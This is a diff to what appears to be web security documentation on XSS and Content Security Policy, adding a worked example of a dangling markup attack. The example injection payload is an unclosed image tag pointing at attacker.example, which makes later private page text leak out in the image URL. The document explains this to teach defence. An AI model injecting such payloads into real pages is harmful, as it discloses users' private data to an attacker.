@@ -308,10 +308,27 @@ Output encoding and sanitization are all about preventing malicious scripts from
 
 The recommended approach to mitigating XSS with a CSP is a [strict CSP](/en-US/docs/Web/HTTP/Guides/CSP#strict_csp), which uses a [nonce](/en-US/docs/Web/HTTP/Guides/CSP#nonces) or a [hash](/en-US/docs/Web/HTTP/Guides/CSP#hashes) to indicate to the browser which scripts it expects to see in the document. If an attacker manages to insert malicious `<script>` elements, then they won't have the correct {{Glossary("Nonce", "nonce")}} or hash, and the browser will not execute them. Additionally, various common XSS vectors are disallowed completely: inline event handlers, `javascript:` URLs, and APIs like `eval()` that execute their arguments as JavaScript.
 
-> [!NOTE]
-> A CSP can block injected JavaScript while unsanitized input still lets an attacker inject HTML. In a dangling markup attack, the browser treats later page content as part of an unterminated attribute instead of executing a script. For example, if a page renders `<p>Search: USER_INPUT</p><p>Private message: example</p>`, the input `<img src="https://attacker.example/collect?data=` can cause the later text to become part of the image URL when a subsequent quote closes the attribute. The request may disclose that text to the attacker. The exact result depends on the surrounding markup and browser behavior.
->
-> This differs from the script and event-handler examples above because the injected markup does not run JavaScript. Resource URL attributes such as `src` are relevant. A CSP can also restrict resource destinations, but output encoding or sanitization remains necessary.
+A CSP can block injected JavaScript while unsanitized input still lets an attacker inject HTML. For example, consider a page that inserts search input into this markup:
+
+```html
+<p>Search: USER_INPUT</p>
+<p>Private message: example</p>
+<span title="next">End</span>
+```
+
+An attacker could supply the following input, leaving the `src` attribute open:
+
+```html
+<img src="https://attacker.example/collect?data=
+```
+
+The resulting HTML is:
+
+```html
+<p>Search: <img src="https://attacker.example/collect?data=</p><p>Private message: example</p><span title="next">End</span>
+```
+
+In this dangling markup attack, the next quote closes the `src` attribute. If the CSP permits the image request, the URL can contain the intervening page content and disclose it to the attacker. Unlike the script and event-handler examples, this attack does not execute JavaScript. Restricting image destinations with CSP can help, but the input should still be encoded or sanitized.
 
 ## Defense summary checklist
 
